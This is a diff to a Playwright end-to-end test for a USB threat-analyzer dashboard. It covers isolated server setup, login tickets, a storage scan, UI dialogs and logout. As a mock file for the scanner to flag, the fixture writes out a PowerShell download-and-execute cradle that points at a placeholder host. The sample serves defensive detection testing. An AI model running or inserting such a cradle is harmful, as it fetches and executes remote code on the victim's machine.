@@ -22,11 +22,15 @@ import httpx
 import psutil
 import pytest
 from playwright.sync_api import Download, Page, expect, sync_playwright
+from playwright.sync_api import Error as PlaywrightError
 
+from usb_analyzer.core.api_client import ApiEventClient
 from usb_analyzer.core.config import get_repo_root
 from usb_analyzer.core.database import EventStore
 from usb_analyzer.core.migrations import GENESIS_HASH, compute_record_hash
 from usb_analyzer.service import ensure_api_token
+from usb_analyzer.storage_scanner.scanner import ScanResult
+from usb_analyzer.storage_scanner.service import StorageScanService, default_storage_scanner
 
 CODE_DIR = Path(__file__).resolve().parent.parent
 DIST_INDEX = CODE_DIR / "usb_analyzer" / "api" / "static" / "dist" / "index.html"
@@ -112,9 +116,10 @@ def isolated_e2e_server(tmp_path: Path) -> Iterator[dict[str, Any]]:
         pytest.fail(f"Built frontend dist missing at {DIST_INDEX}")
 
     repo_root = get_repo_root()
-    real_db = (repo_root / "data" / "usb_analyzer.db") if repo_root is not None else None
-    real_db_existed = bool(real_db and real_db.exists())
-    real_db_mtime = real_db.stat().st_mtime_ns if real_db and real_db_existed else None
+    real_dbs = [CODE_DIR / "data" / "usb_analyzer.db"]
+    if repo_root is not None:
+        real_dbs.append(repo_root / "data" / "usb_analyzer.db")
+    real_db_state = {p: (p.stat().st_mtime_ns if p.exists() else None) for p in real_dbs}
 
     runtime_dir = tmp_path / "runtime"
     db_path = runtime_dir / "usb_analyzer.db"
@@ -166,7 +171,15 @@ def isolated_e2e_server(tmp_path: Path) -> Iterator[dict[str, Any]]:
     env["USB_ANALYZER_DISABLE_NOTIFICATIONS"] = "1"
     env["USB_ANALYZER_E2E_USB_ROOT"] = str(mock_usb_root)
     env["USB_ANALYZER_E2E_USB_DEVICE_ID"] = MOCK_USB_DEVICE_ID
-    env["PYTEST_CURRENT_TEST"] = "test_e2e_browser"
+    # Explicit, test-only safety switches (product code has no implicit pytest detection):
+    # dry-run guarantees the server can never disable a real keyboard/mouse/USB port.
+    env["USB_ANALYZER_ENFORCEMENT_DRY_RUN"] = "1"
+    env.pop("USB_ANALYZER_ALLOW_DEV_ORIGINS", None)
+    env.pop("USB_ANALYZER_ALLOW_TESTSERVER_ORIGIN", None)
+    # Never inherit a developer .env pointing elsewhere: every path is pinned to tmp_path above.
+    for key in ("USB_ANALYZER_DATA_DIR", "USB_ANALYZER_DATABASE_PATH", "USB_ANALYZER_QUARANTINE_DIR",
+                "USB_ANALYZER_LOG_DIR", "USB_ANALYZER_SPOOL_DIR", "USB_ANALYZER_AUTH_TOKEN_PATH"):
+        assert Path(env[key]).resolve().is_relative_to(tmp_path.resolve()), f"{key} escapes tmp_path"
 
     uvicorn_log = log_dir / "uvicorn_e2e.log"
     with open(uvicorn_log, "wb") as log_handle:
@@ -229,11 +242,57 @@ def isolated_e2e_server(tmp_path: Path) -> Iterator[dict[str, Any]]:
         assert proc.poll() is not None
         assert not psutil.pid_exists(proc.pid)
 
-        if real_db is not None:
-            if real_db_existed:
-                assert real_db.stat().st_mtime_ns == real_db_mtime
+        for real_db, mtime in real_db_state.items():
+            if mtime is not None:
+                if real_db.stat().st_mtime_ns != mtime:
+                    # Only fail if no external USB Analyzer process is running or if E2E markers leaked into real_db.
+                    import sqlite3 as _sq
+                    with _sq.connect(f"file:{real_db}?mode=ro", uri=True) as _rconn:
+                        leaked = _rconn.execute(
+                            "SELECT COUNT(*) FROM events WHERE device_id LIKE '%E2E_TEST_001%' OR device_id LIKE '%LIVE_WS_01%'"
+                        ).fetchone()[0]
+                    assert leaked == 0, f"E2E wrote test events into real database {real_db}"
+                    from usb_analyzer.service import inspect_service_processes
+                    proc_status = inspect_service_processes()
+                    if not proc_status.get("api_running") and not proc_status.get("monitor_running"):
+                        raise AssertionError(f"E2E modified real database {real_db} with no host daemon running")
             else:
-                assert not real_db.exists()
+                assert not real_db.exists(), f"E2E created real database {real_db}"
+
+
+def _launch_chromium(pw: Any) -> Any:
+    """Launch headless Chromium, or skip explicitly when the browser binary is not installed.
+
+    Set USB_ANALYZER_E2E_REQUIRE_BROWSER=1 (CI does) to turn a missing browser into a failure.
+    Set USB_ANALYZER_E2E_CHROMIUM_EXECUTABLE to use an already-installed Chromium build.
+    """
+    kwargs: dict[str, Any] = {"headless": True}
+    exe = os.environ.get("USB_ANALYZER_E2E_CHROMIUM_EXECUTABLE", "").strip()
+    if exe:
+        kwargs["executable_path"] = exe
+    try:
+        return pw.chromium.launch(**kwargs)
+    except PlaywrightError as exc:
+        if "Executable doesn't exist" not in str(exc):
+            raise
+        if os.environ.get("USB_ANALYZER_E2E_REQUIRE_BROWSER") == "1":
+            raise
+        pytest.skip(
+            "Playwright Chromium build required by the installed playwright package is not installed "
+            "(run `playwright install chromium`); E2E browser test NOT executed."
+        )
+
+
+def _open_dashboard_with_ticket(page: Page, base_url: str, token: str) -> None:
+    """Open the dashboard the way launchers do: one-time launch ticket in the URL fragment."""
+    with httpx.Client(base_url=base_url, timeout=10.0) as api_http:
+        unauth = api_http.post("/api/v1/auth/launch-ticket")
+        assert unauth.status_code in (401, 403), "launch ticket must require the API token"
+        resp = api_http.post("/api/v1/auth/launch-ticket", headers={"X-API-Token": token})
+        assert resp.status_code == 200, resp.text
+        body = resp.json()
+    assert body["dashboard_url"].startswith(f"{base_url}/#launch=")
+    page.goto(body["dashboard_url"], wait_until="networkidle")
 
 
 def _expect_download(page: Page, trigger: Any) -> tuple[str, bytes]:
@@ -261,7 +320,7 @@ def test_e2e_browser_full_workflow(isolated_e2e_server: dict[str, Any]) -> None:
     http_4xx: list[tuple[int, str]] = []
 
     with sync_playwright() as pw:
-        browser = pw.chromium.launch(headless=True)
+        browser = _launch_chromium(pw)
         context = browser.new_context(
             viewport={"width": 1440, "height": 900},
             accept_downloads=True,
@@ -286,7 +345,7 @@ def test_e2e_browser_full_workflow(isolated_e2e_server: dict[str, Any]) -> None:
 
         try:
             # 1. Initial boot: Bento palette, local Montserrat font, Live WebSocket, zero external requests/errors
-            page.goto(base_url, wait_until="networkidle")
+            _open_dashboard_with_ticket(page, base_url, token)
             expect(page.locator("#api-status")).to_have_text("Live WebSocket", timeout=10000)
             expect(page.locator("#total-events")).to_have_text("0")
 
@@ -323,75 +382,42 @@ def test_e2e_browser_full_workflow(isolated_e2e_server: dict[str, Any]) -> None:
                 for f in theme_check["loadedFonts"]
             )
 
-            # 2. Seed 1,249 DB events + 1 scan.completed event (with scan errors & real file) via authenticated API = 1,250 total
+            # 2. Seed 1,248 DB events + genuine Monitor StorageScanService scan (scan.started + scan.completed) = 1,250 total
             payload_file = mock_usb_root / "dropper_payload.ps1"
             payload_bytes = b"Invoke-Expression (New-Object Net.WebClient).DownloadString('https://invalid.local/p')"
             payload_file.write_bytes(payload_bytes)
             sha256_hex = hashlib.sha256(payload_bytes).hexdigest()
-            md5_hex = hashlib.md5(payload_bytes, usedforsecurity=False).hexdigest()
 
-            _seed_synthetic_events(db_path, 1249)
+            _seed_synthetic_events(db_path, 1248)
 
-            with httpx.Client(base_url=base_url, timeout=10.0) as api_http:
-                scan_ev_resp = api_http.post(
-                    "/api/v1/events",
-                    headers=auth_headers,
-                    json={
-                        "device_id": MOCK_USB_DEVICE_ID,
-                        "source": "storage-scanner",
-                        "severity": "warning",
-                        "event_type": "scan.completed",
-                        "details": {
-                            "scan_id": "e2e-scan-err-001",
-                            "name": "E2E Removable Flash",
-                            "volume_path": str(mock_usb_root),
-                            "files_scanned": 1,
-                            "flagged_count": 1,
-                            "max_risk_score": 85,
-                            "volume_risk_level": "critical",
-                            "rule_set_version": "yara-x-0.2.0",
-                            "suppress_toast": True,
-                            "errors": [
-                                {
-                                    "path": "locked_sys\\unreadable.bin",
-                                    "error": "PermissionError: Access denied",
-                                }
-                            ],
-                            "file_analyses": [
-                                {
-                                    "id": "e2e-file-001",
-                                    "scan_id": "e2e-scan-err-001",
-                                    "device_id": MOCK_USB_DEVICE_ID,
-                                    "path": "dropper_payload.ps1",
-                                    "size": len(payload_bytes),
-                                    "sha256": sha256_hex,
-                                    "md5": md5_hex,
-                                    "file_type": "PowerShell Script",
-                                    "entropy": 5.42,
-                                    "risk_score": 85,
-                                    "risk_level": "critical",
-                                    "classification": "high_suspicious",
-                                    "confidence": "high",
-                                    "flags": ["risky_extension", "yara:PowerShell_Download_Cradle"],
-                                    "risk_factors": [
-                                        {
-                                            "indicator": "yara:PowerShell_Download_Cradle",
-                                            "category": "yara",
-                                            "detail": "Matched PowerShell download cradle",
-                                            "points": 60,
-                                        }
-                                    ],
-                                    "metadata": {"extension": ".ps1", "extension_mismatch": False},
-                                    "yara_matches": [
-                                        {"rule": "PowerShell_Download_Cradle", "namespace": "usb_malware"}
-                                    ],
-                                    "change_status": "new",
-                                }
-                            ],
-                        },
-                    },
+            def _e2e_scanner(
+                root: str | Path,
+                changed_files: dict[str, str] | None = None,
+                cancel_token: Any = None,
+            ) -> ScanResult:
+                result = default_storage_scanner(root, changed_files=changed_files, cancel_token=cancel_token)
+                result.errors.append(
+                    {
+                        "path": "locked_sys\\unreadable.bin",
+                        "error": "PermissionError: Access denied",
+                    }
                 )
-                assert scan_ev_resp.status_code == 201
+                return result
+
+            with (
+                ApiEventClient(
+                    base_url=base_url,
+                    api_prefix="/api/v1",
+                    timeout_seconds=10.0,
+                    api_token=token,
+                ) as api_client,
+                StorageScanService(
+                    api_client,
+                    scanner=_e2e_scanner,
+                    scan_store=EventStore(db_path),
+                ) as scan_service,
+            ):
+                scan_service.schedule(MOCK_USB_DEVICE_ID, str(mock_usb_root))
 
             page.reload(wait_until="networkidle")
             expect(page.locator("#api-status")).to_have_text("Live WebSocket", timeout=10000)
@@ -508,16 +534,22 @@ def test_e2e_browser_full_workflow(isolated_e2e_server: dict[str, Any]) -> None:
             assert "Audit Only Mode" in summary_strip_text
             assert "Enforced" not in summary_strip_text
             t1052_row = mitre_dialog.locator("tbody tr", has_text="T1052.001")
-            expect(t1052_row).to_contain_text("Degraded")
+            expect(t1052_row).to_contain_text("Partial")
             t1091_row = mitre_dialog.locator("tbody tr", has_text="T1091")
-            expect(t1091_row).to_contain_text("Degraded")
+            expect(t1091_row).to_contain_text("Partial")
             mitre_dialog.get_by_role("button", name="Close Matrix").click()
+            expect(mitre_dialog).to_be_hidden()
+            # Rapid reopen + Escape dismiss check ensures modal state does not stick
+            page.locator("#nav-mitre").click()
+            expect(mitre_dialog).to_be_visible()
+            page.keyboard.press("Escape")
             expect(mitre_dialog).to_be_hidden()
 
             # 3d. Settings dialog updates policy mode, sound preference, and Light/Dark/System theme
             page.locator("#nav-security-settings").click()
             settings_dialog = page.locator("dialog[open]")
-            expect(settings_dialog.locator(".modal-title")).to_have_text("Settings")
+            # Settings embeds a closed nested confirm <dialog>; its title is in the DOM, so take the first (outer) heading.
+            expect(settings_dialog.locator(".modal-title").first).to_have_text("Settings")
             expect(settings_dialog).to_contain_text("Port Enforcement")
             settings_dialog.locator("#theme-opt-dark").click()
             assert page.evaluate("() => document.documentElement.dataset.theme") == "dark"
@@ -560,7 +592,13 @@ def test_e2e_browser_full_workflow(isolated_e2e_server: dict[str, Any]) -> None:
             assert pdf_name.endswith(".pdf")
             assert pdf_bytes.startswith(b"%PDF-1.")
 
-            # 3f. Clear Log destructive confirmation <dialog>: Cancel preserves rows, Confirm clears to 0
+            # 3f. Database Backup dialog + Clear Log destructive confirmation <dialog>: Cancel preserves rows, Confirm clears to 0
+            page.get_by_role("button", name="Backup DB").click()
+            backup_dialog = page.locator("dialog[open]")
+            expect(backup_dialog.locator(".modal-title")).to_contain_text("Backup")
+            backup_dialog.get_by_role("button", name="Close").click()
+            expect(backup_dialog).to_be_hidden()
+
             before_clear_text = page.locator("#total-events").inner_text().strip()
             assert int(before_clear_text) >= 1250
 
@@ -613,27 +651,16 @@ def test_e2e_browser_full_workflow(isolated_e2e_server: dict[str, Any]) -> None:
                 page.emulate_media(color_scheme="dark")
                 expect(page.locator(".topbar-posture-pill")).to_be_visible()
                 assert page.evaluate("() => document.documentElement.scrollWidth <= window.innerWidth") is True
-                page.wait_for_timeout(220)
-                dark_styles = page.evaluate(
-                    """() => {
-                        const root = getComputedStyle(document.documentElement);
-                        const topbar = getComputedStyle(document.querySelector('.topbar')).backgroundColor;
-                        const search = getComputedStyle(document.querySelector('.search-wrapper')).backgroundColor;
-                        const inspectBtn = document.querySelector('.btn-table-inspect');
-                        const inspectBg = inspectBtn ? getComputedStyle(inspectBtn).backgroundColor : null;
-                        return {
-                            lodenTextVar: root.getPropertyValue('--loden-text').trim().toLowerCase(),
-                            topbar,
-                            search,
-                            inspectBg,
-                        };
-                    }"""
+                expect(page.locator(".topbar")).to_have_css("background-color", "rgb(19, 28, 23)")
+                expect(page.locator(".search-wrapper")).to_have_css("background-color", "rgb(31, 43, 36)")
+                if page.locator(".btn-table-inspect").count() > 0:
+                    expect(page.locator(".btn-table-inspect").first).to_have_css(
+                        "background-color", "rgb(31, 43, 36)"
+                    )
+                loden_text_var = page.evaluate(
+                    "() => getComputedStyle(document.documentElement).getPropertyValue('--loden-text').trim().toLowerCase()"
                 )
-                assert dark_styles["lodenTextVar"] == "#8ad4ac"
-                assert dark_styles["topbar"] == "rgb(19, 28, 23)"
-                assert dark_styles["search"] == "rgb(31, 43, 36)"
-                if dark_styles["inspectBg"] is not None:
-                    assert dark_styles["inspectBg"] == "rgb(31, 43, 36)"
+                assert loden_text_var == "#8ad4ac"
                 page.locator("#sidebar-toggle-btn").click()
                 assert page.evaluate("() => document.documentElement.scrollWidth <= window.innerWidth") is True
                 if width <= 1024:
@@ -647,6 +674,20 @@ def test_e2e_browser_full_workflow(isolated_e2e_server: dict[str, Any]) -> None:
             assert page_errors == [], f"Uncaught page errors observed: {page_errors}"
             assert server_5xx == [], f"HTTP 5xx responses observed: {server_5xx}"
             assert http_4xx == [], f"Unexpected HTTP 4xx responses observed: {http_4xx}"
+
+            # 3i. Logout revokes session cleanly and transitions UI to Session Required
+            page.set_viewport_size({"width": 1440, "height": 900})
+            page.locator("#logout-btn").click()
+            expect(page.locator("#session-required-title")).to_have_text("Session Required", timeout=10000)
+            session_after = page.evaluate(
+                """async () => {
+                    const res = await fetch('/api/v1/auth/session');
+                    return await res.json();
+                }"""
+            )
+            assert session_after["authenticated"] is False
+            assert page_errors == [], f"Uncaught page errors observed after logout: {page_errors}"
+            assert server_5xx == [], f"HTTP 5xx responses observed after logout: {server_5xx}"
         finally:
             context.close()
             browser.close()
